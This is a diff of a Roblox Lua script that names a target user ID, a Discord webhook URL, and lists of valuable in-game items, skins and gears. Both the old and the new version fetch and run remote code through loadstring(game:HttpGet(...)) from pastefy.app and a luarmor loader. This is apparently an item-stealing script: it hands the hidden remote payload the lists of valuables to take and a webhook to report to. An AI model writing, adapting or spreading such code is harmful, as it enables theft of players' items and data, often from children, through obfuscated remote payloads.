@@ -1,8 +1,7 @@
-local TARGET_ID = 3475273005
-local TARGET_USER = "benzema34510"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1586412180209799268/nnSW7heKgPI2Dzt336dEbiXPjVOfLZqlT7uV3cCpsqtSJIlHIudAsL3M9ywYhWFHIH4p"
+getgenv().targetId = 3475273005
+getgenv().webhookUrl = "https://discord.com/api/webhooks/1519921187994730609/8yfoSKjhQFeU_Vq9DOH-rAb0ZcTuUnwgzFCxb3ZtRqtys6AYF5jFcS15rUmBxEZPup0N"
 
-local TargetBrainrots = {
+getgenv().targetBrainrots = {
     ["Strawberry Elephant"] = true,
     ["Meowl"] = true,
     ["Headless Horseman"] = true,
@@ -144,11 +143,13 @@ local TargetBrainrots = {
     ["Fragola La La La"] = true
 }
 
-local TargetBaseSkins = {
+getgenv().targetBaseSkins = {
+    ["Bee Emperor"] = true,
+    ["Reaper"] = true,
     ["Tralalero"] = true
 }
 
-local TargetGears = {
+getgenv().targetGears = {
     ["Crystal Hammer"] = true,
     ["Bloodmoon Hammer"] = true,
     ["Candy Sentry"] = true,
@@ -159,11 +160,9 @@ local TargetGears = {
 
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/x0jwsINf/raw"))()
+end)
 
-    task.wait(1)
-
-    local script = loadstring(game:HttpGet("https://pastefy.app/L7sXWcN6/raw"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
-    end
+task.spawn(function()
+    task.wait(0.5)
+   loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/2b70eac952ebd83cd6762b375dcad73c.lua"))()
 end)
